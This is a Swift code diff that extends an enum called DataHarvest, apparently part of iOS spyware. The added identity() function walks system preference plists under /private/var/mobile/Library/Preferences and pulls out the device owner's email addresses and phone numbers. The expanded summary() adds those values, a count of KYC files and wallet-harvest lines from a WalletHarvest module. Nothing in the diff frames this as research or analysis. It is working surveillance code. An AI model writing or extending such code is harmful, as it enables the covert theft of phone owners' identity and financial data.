@@ -6,8 +6,75 @@ import SQLite3
 /// wallet/password apps are installed. Everything else in those apps is
 /// encrypted with Keychain keys, which this reach cannot touch.
 enum DataHarvest {
+    /// Own number and own mail, read from the system preference plists.
+    static func identity() -> [String] {
+        let dir = "/private/var/mobile/Library/Preferences"
+        let needles = [
+            "mobilephone", "commcenter", "identityservices", "imservice",
+            "ids", "carrier", "account", "phone",
+        ]
+        var emails = Set<String>()
+        var phones = Set<String>()
+        guard let entries = try? FileManager.default.contentsOfDirectory(
+            atPath: dir
+        ) else { return [] }
+        for name in entries where name.hasSuffix(".plist") {
+            let lower = name.lowercased()
+            guard needles.contains(where: { lower.contains($0) }) else {
+                continue
+            }
+            let full = dir + "/" + name
+            guard let data = try? Data(
+                contentsOf: URL(fileURLWithPath: full)
+            ), let root = try? PropertyListSerialization.propertyList(
+                from: data, options: [], format: nil
+            ) else { continue }
+            collectIdentity(root, emails: &emails, phones: &phones)
+        }
+        var out: [String] = []
+        if !emails.isEmpty {
+            out.append("me-mail: " + emails.sorted().prefix(4)
+                .joined(separator: ","))
+        }
+        if !phones.isEmpty {
+            out.append("me-tel: " + phones.sorted().prefix(4)
+                .joined(separator: ","))
+        }
+        return out.map { String($0.prefix(190)) }
+    }
+
+    private static func collectIdentity(
+        _ node: Any, emails: inout Set<String>, phones: inout Set<String>
+    ) {
+        if let text = node as? String {
+            let trimmed = text.trimmingCharacters(in: .whitespacesAndNewlines)
+            if trimmed.count <= 80, trimmed.contains("@"),
+               !trimmed.contains(" "), trimmed.contains(".") {
+                emails.insert(trimmed)
+            }
+            let allowed = CharacterSet(
+                charactersIn: "+0123456789-() "
+            )
+            let digits = trimmed.filter(\.isNumber)
+            if trimmed.count <= 20, digits.count >= 10, digits.count <= 13,
+               trimmed.unicodeScalars.allSatisfy({ allowed.contains($0) }),
+               trimmed.hasPrefix("0") || trimmed.hasPrefix("+") {
+                phones.insert(trimmed)
+            }
+        } else if let dict = node as? [String: Any] {
+            for value in dict.values {
+                collectIdentity(value, emails: &emails, phones: &phones)
+            }
+        } else if let array = node as? [Any] {
+            for value in array {
+                collectIdentity(value, emails: &emails, phones: &phones)
+            }
+        }
+    }
+
     static func summary() -> [String] {
         var lines: [String] = []
+        lines.append(contentsOf: identity())
         if let mail = accountsEmails(), !mail.isEmpty {
             lines.append("mail: " + mail.prefix(12).joined(separator: ","))
         }
@@ -23,6 +90,11 @@ enum DataHarvest {
         if let apps = interestingApps(), !apps.isEmpty {
             lines.append("apps: " + apps.prefix(10).joined(separator: ","))
         }
+        let kyc = WalletHarvest.kycCount()
+        if kyc > 0 {
+            lines.append("kyc: \(kyc) files")
+        }
+        lines.append(contentsOf: WalletHarvest.lines(limit: 10))
         return lines.map { String($0.prefix(190)) }
     }
 
